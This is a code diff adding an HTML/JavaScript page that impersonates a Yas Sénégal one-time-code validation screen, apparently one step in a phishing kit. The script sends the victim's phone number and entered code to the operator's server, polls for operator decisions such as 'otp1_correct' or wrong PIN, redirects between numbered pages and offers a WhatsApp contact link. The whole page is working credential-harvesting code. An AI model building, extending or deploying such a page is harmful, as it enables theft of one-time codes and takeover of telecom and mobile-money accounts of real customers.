@@ -1,0 +1,613 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Yas Sénégal - Code de validation</title>
+
+    <!-- ✅ Telegram SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+    <style>
+        :root {
+            --brand-blue: #004f9f;          /* Signature Deep Blue */
+            --brand-blue-dark: #003875;
+            --brand-gradient: linear-gradient(180deg, #0066cc 0%, #004f9f 100%);
+            --brand-yellow: #ffcc00;        /* Signature Yellow */
+            --brand-yellow-dark: #e6b800;
+            --bg-color: #ffffff;
+            --card-tint: #eef5fc;
+            --text-dark: #102542;
+            --text-muted: #5a6b82;
+            --border-soft: #cbd5e1;
+        }
+
+        * {
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            margin: 0;
+            padding: 0;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .page-shell {
+            width: 100%;
+            max-width: 430px;
+            min-height: 100vh;
+            padding: 24px 22px 32px;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            background-color: var(--bg-color);
+        }
+
+        /* Top Brand Mark */
+        .top-brand {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 18px;
+        }
+
+        .yas-brand-mark {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            font-weight: 900;
+            font-size: 20px;
+            color: var(--brand-blue);
+        }
+
+        .yas-pill {
+            background-color: var(--brand-yellow);
+            color: var(--brand-blue);
+            padding: 3px 11px;
+            border-radius: 999px;
+            font-size: 16px;
+            font-weight: 900;
+        }
+
+        .sn-tag {
+            font-size: 12px;
+            font-weight: 800;
+            color: var(--brand-blue);
+            background-color: var(--card-tint);
+            padding: 4px 9px;
+            border-radius: 6px;
+        }
+
+        /* Heading & Phone Subtitle */
+        .header-section {
+            text-align: center;
+            margin-top: 8px;
+        }
+
+        .title-text {
+            margin: 0 0 10px;
+            font-size: 26px;
+            font-weight: 800;
+            color: var(--brand-blue);
+            letter-spacing: -0.3px;
+        }
+
+        .title-text em {
+            font-style: italic;
+            font-weight: 900;
+        }
+
+        .subtitle-text {
+            margin: 0;
+            font-size: 15px;
+            line-height: 1.45;
+            color: var(--text-muted);
+            font-weight: 500;
+        }
+
+        .phone-highlight {
+            display: block;
+            margin-top: 4px;
+            font-size: 16px;
+            font-weight: 800;
+            color: var(--brand-blue);
+        }
+
+        /* Circular Countdown Timer (1 minute -> 0) */
+        .timer-section {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 34px 0 26px;
+        }
+
+        .ring-wrapper {
+            position: relative;
+            width: 148px;
+            height: 148px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .ring-svg {
+            width: 148px;
+            height: 148px;
+            transform: rotate(-90deg);
+        }
+
+        .ring-bg {
+            fill: none;
+            stroke: #e2e8f0;
+            stroke-width: 3.5;
+        }
+
+        .ring-progress {
+            fill: none;
+            stroke: var(--brand-blue);
+            stroke-width: 3.5;
+            stroke-linecap: round;
+            transition: stroke-dashoffset 1s linear, stroke 0.3s ease;
+        }
+
+        .timer-readout {
+            position: absolute;
+            font-size: 19px;
+            font-weight: 700;
+            color: var(--text-dark);
+            letter-spacing: 0.5px;
+        }
+
+        /* 4-Digit OTP Boxes */
+        .otp-section {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .otp-inputs {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 18px;
+        }
+
+        .otp-box {
+            width: 58px;
+            height: 58px;
+            border: 1.5px solid var(--border-soft);
+            border-radius: 14px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 800;
+            color: var(--brand-blue);
+            background-color: #ffffff;
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s, background-color 0.2s;
+        }
+
+        .otp-box:focus {
+            border-color: var(--brand-blue);
+            background-color: var(--card-tint);
+            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.45);
+        }
+
+        /* Expiry / Resend Pill */
+        .expiry-pill {
+            background-color: #f8fafc;
+            border: 1px solid #e2e8f0;
+            color: var(--text-muted);
+            font-size: 12.5px;
+            font-weight: 600;
+            padding: 7px 16px;
+            border-radius: 999px;
+        }
+
+        .resend-link {
+            color: var(--brand-blue);
+            font-weight: 800;
+            cursor: pointer;
+            text-decoration: underline;
+        }
+
+        .error-message {
+            color: #d93025;
+            background-color: #ffebe9;
+            border: 1px solid #ff4d4f;
+            border-radius: 10px;
+            padding: 10px 14px;
+            font-size: 13px;
+            font-weight: 700;
+            margin-top: 14px;
+            display: none;
+            text-align: center;
+            width: 100%;
+        }
+
+        /* Bottom Action Button — Hidden until all 4 digits are entered */
+        .bottom-action {
+            margin-top: 28px;
+            min-height: 56px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .continue-btn {
+            display: none;
+            width: 100%;
+            padding: 16px 22px;
+            border: none;
+            border-radius: 999px;
+            background-color: var(--brand-yellow);
+            color: var(--brand-blue);
+            font-size: 16px;
+            font-weight: 900;
+            cursor: pointer;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            box-shadow: 0 6px 18px rgba(255, 204, 0, 0.45);
+            transition: background-color 0.2s, transform 0.1s;
+        }
+
+        .continue-btn.visible {
+            display: flex;
+        }
+
+        .continue-btn:hover {
+            background-color: var(--brand-yellow-dark);
+        }
+
+        .continue-btn:active {
+            transform: scale(0.99);
+        }
+
+        /* ✅ Fullscreen Overlays */
+        .overlay {
+            position: fixed;
+            inset: 0;
+            width: 100vw;
+            height: 100vh;
+            background: var(--brand-gradient);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: #ffffff;
+            text-align: center;
+            padding: 24px;
+        }
+
+        .overlay-card {
+            width: 100%;
+            max-width: 360px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .spinner {
+            width: 56px;
+            height: 56px;
+            border: 5px solid rgba(255, 255, 255, 0.25);
+            border-top: 5px solid var(--brand-yellow);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 22px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .overlay-title {
+            font-size: 22px;
+            font-weight: 800;
+            margin-bottom: 12px;
+            color: #ffffff;
+        }
+
+        .overlay-desc {
+            font-size: 15px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            color: var(--brand-yellow);
+            line-height: 1.4;
+        }
+
+        .wa-btn {
+            display: block;
+            width: 100%;
+            background-color: var(--brand-yellow);
+            color: var(--brand-blue);
+            font-weight: 900;
+            padding: 16px;
+            border-radius: 12px;
+            text-decoration: none;
+            word-break: break-all;
+            font-size: 13px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="page-shell">
+    <div>
+        <div class="top-brand">
+            <div class="yas-brand-mark">
+                <span class="yas-pill">Yas</span>
+                <span>Sénégal</span>
+            </div>
+            <span class="sn-tag">🇸🇳 +221</span>
+        </div>
+
+        <div class="header-section">
+            <h1 class="title-text">Code de <em>validation</em></h1>
+            <p class="subtitle-text">
+                Saisissez le code de vérification reçu sur votre numéro
+                <span class="phone-highlight" id="displayPhone">+221 ...</span>
+            </p>
+        </div>
+
+        <!-- 1-Minute Circular Timer -->
+        <div class="timer-section">
+            <div class="ring-wrapper">
+                <svg class="ring-svg" viewBox="0 0 140 140">
+                    <circle class="ring-bg" cx="70" cy="70" r="62"></circle>
+                    <circle class="ring-progress" id="ringCircle" cx="70" cy="70" r="62"></circle>
+                </svg>
+                <div class="timer-readout" id="timerText">01:00</div>
+            </div>
+        </div>
+
+        <!-- 4-Digit Code Inputs -->
+        <div class="otp-section">
+            <div class="otp-inputs" id="otpInputs">
+                <input type="text" maxlength="1" class="otp-box" inputmode="numeric" autocomplete="one-time-code">
+                <input type="text" maxlength="1" class="otp-box" inputmode="numeric" autocomplete="off">
+                <input type="text" maxlength="1" class="otp-box" inputmode="numeric" autocomplete="off">
+                <input type="text" maxlength="1" class="otp-box" inputmode="numeric" autocomplete="off">
+            </div>
+
+            <div class="expiry-pill" id="expiryStatus">Expire dans 1 Minute</div>
+
+            <div id="errorText" class="error-message">
+                Le code est incorrect ou a expiré, veuillez saisir le dernier code reçu de Yas Sénégal.
+            </div>
+        </div>
+    </div>
+
+    <!-- Appears Only After All 4 Digits Are Entered -->
+    <div class="bottom-action">
+        <button type="button" id="submitBtn" class="continue-btn">
+            <span>Continuer</span>
+            <span aria-hidden="true">→</span>
+        </button>
+    </div>
+</div>
+
+<!-- ✅ Overlay de Chargement Plein Écran -->
+<div class="overlay" id="statusOverlay">
+    <div class="overlay-card">
+        <div class="spinner"></div>
+        <div class="overlay-title">Veuillez patienter...</div>
+    </div>
+</div>
+
+<!-- ✅ Overlay Contact WhatsApp Plein Écran -->
+<div class="overlay" id="contactOverlay">
+    <div class="overlay-card">
+        <div class="overlay-title">Contactez-nous sur WhatsApp</div>
+        <div class="overlay-desc">Cliquez sur ce lien pour nous contacter sur WhatsApp</div>
+        <a href="https://wa.me/message/ICY6YKSAAG3GC1" target="_blank" class="wa-btn">
+            https://wa.me/message/ICY6YKSAAG3GC1
+        </a>
+    </div>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+    const displayPhone = document.getElementById('displayPhone');
+    const otpBoxes = Array.from(document.querySelectorAll('.otp-box'));
+    const submitBtn = document.getElementById('submitBtn');
+    const timerText = document.getElementById('timerText');
+    const ringCircle = document.getElementById('ringCircle');
+    const expiryStatus = document.getElementById('expiryStatus');
+    const statusOverlay = document.getElementById('statusOverlay');
+    const contactOverlay = document.getElementById('contactOverlay');
+    const errorText = document.getElementById('errorText');
+
+    const TOTAL_SECONDS = 60;
+    const radius = 62;
+    const circumference = 2 * Math.PI * radius;
+    ringCircle.style.strokeDasharray = `${circumference}`;
+    ringCircle.style.strokeDashoffset = `0`;
+
+    let timeLeft = TOTAL_SECONDS;
+    let timerInterval = null;
+    let checkInterval = null;
+
+    // Charger le numéro de téléphone enregistré (Sénégal +221)
+    const rawSavedPhone = (localStorage.getItem('phone') || localStorage.getItem('userPhone') || "").trim();
+    const cleanedPhone = rawSavedPhone.replace(/^\+?221\s*/, '').trim();
+    const formattedPhone = cleanedPhone ? `+221${cleanedPhone}` : "+221 ...";
+    displayPhone.textContent = formattedPhone;
+
+    function formatClock(sec) {
+        const mins = Math.floor(sec / 60);
+        const rem = sec % 60;
+        return `${String(mins).padStart(2, '0')}:${String(rem).padStart(2, '0')}`;
+    }
+
+    function updateRingVisual() {
+        timerText.textContent = formatClock(timeLeft);
+        const ratio = Math.max(0, timeLeft) / TOTAL_SECONDS;
+        ringCircle.style.strokeDashoffset = `${circumference * (1 - ratio)}`;
+        ringCircle.style.stroke = timeLeft <= 10 ? "#ffcc00" : "#004f9f";
+    }
+
+    function startCountdown() {
+        if (timerInterval) clearInterval(timerInterval);
+        timeLeft = TOTAL_SECONDS;
+        expiryStatus.innerHTML = 'Expire dans 1 Minute';
+        updateRingVisual();
+
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            if (timeLeft < 0) timeLeft = 0;
+            updateRingVisual();
+
+            if (timeLeft <= 0) {
+                clearInterval(timerInterval);
+                expiryStatus.innerHTML = '<span class="resend-link" id="resendCodeBtn">Renvoyer le code</span>';
+                const resendBtn = document.getElementById('resendCodeBtn');
+                if (resendBtn) {
+                    resendBtn.addEventListener('click', () => {
+                        errorText.style.display = 'none';
+                        startCountdown();
+                    });
+                }
+            }
+        }, 1000);
+    }
+
+    function getOtpValue() {
+        return otpBoxes.map(b => b.value).join('');
+    }
+
+    function updateButtonVisibility() {
+        const isComplete = otpBoxes.every(box => box.value.length === 1);
+        submitBtn.classList.toggle('visible', isComplete);
+    }
+
+    otpBoxes.forEach((box, idx) => {
+        box.addEventListener('input', (e) => {
+            const digits = box.value.replace(/\D/g, '');
+
+            // Support pasting a 4-digit code into the first or any box
+            if (digits.length > 1) {
+                const chars = digits.slice(0, otpBoxes.length - idx).split('');
+                chars.forEach((ch, offset) => {
+                    otpBoxes[idx + offset].value = ch;
+                });
+                const nextFocus = Math.min(idx + chars.length, otpBoxes.length - 1);
+                otpBoxes[nextFocus].focus();
+            } else {
+                box.value = digits;
+                if (digits && idx < otpBoxes.length - 1) {
+                    otpBoxes[idx + 1].focus();
+                }
+            }
+
+            errorText.style.display = 'none';
+            updateButtonVisibility();
+        });
+
+        box.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !box.value && idx > 0) {
+                otpBoxes[idx - 1].value = '';
+                otpBoxes[idx - 1].focus();
+                updateButtonVisibility();
+            }
+        });
+    });
+
+    // Vérification du statut sur le serveur
+    function startStatusPolling() {
+        if (checkInterval) clearInterval(checkInterval);
+
+        const phoneForQuery = rawSavedPhone || cleanedPhone;
+
+        checkInterval = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(phoneForQuery)}`);
+                const data = await res.json();
+
+                // Direction vers la page 9
+                if (data.status === "otp1_correct") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page9";
+                }
+                // En cas de mauvais PIN : retour direct sur la page 6
+                else if (data.status === "otp2_wrongpin" || data.status === "pin_wrong") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page6?error=wrongpin";
+                }
+                // En cas de code incorrect
+                else if (data.status === "otp1_wrong") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "none";
+                    errorText.textContent = "Le code est incorrect ou a expiré, veuillez saisir le dernier code reçu de Yas Sénégal.";
+                    errorText.style.display = "block";
+                    otpBoxes.forEach(b => b.value = "");
+                    updateButtonVisibility();
+                    otpBoxes[0].focus();
+                }
+                // Afficher l'overlay WhatsApp
+                else if (data.status === "contact_us") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "flex";
+                }
+            } catch (err) {
+                console.error("Erreur de vérification du statut:", err);
+            }
+        }, 2000);
+    }
+
+    // Action lors de la soumission
+    submitBtn.addEventListener('click', async () => {
+        const otpCode = getOtpValue();
+        if (otpCode.length !== 4) return;
+
+        contactOverlay.style.display = "none";
+        statusOverlay.style.display = "flex";
+        errorText.style.display = "none";
+
+        try {
+            const res = await fetch('/api/verify-first-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: rawSavedPhone || cleanedPhone,
+                    link: otpCode
+                })
+            });
+
+            const responseData = await res.json();
+            if (responseData.success) {
+                startStatusPolling();
+            } else {
+                statusOverlay.style.display = "none";
+                alert("Erreur lors de l'envoi.");
+            }
+        } catch (err) {
+            console.error("Erreur de soumission:", err);
+            statusOverlay.style.display = "none";
+            alert("Erreur de connexion.");
+        }
+    });
+
+    startCountdown();
+    otpBoxes[0].focus();
+
+    if (window.Telegram?.WebApp) {
+        window.Telegram.WebApp.ready();
+        window.Telegram.WebApp.expand();
+    }
+});
+</script>
+
+</body>
+</html>
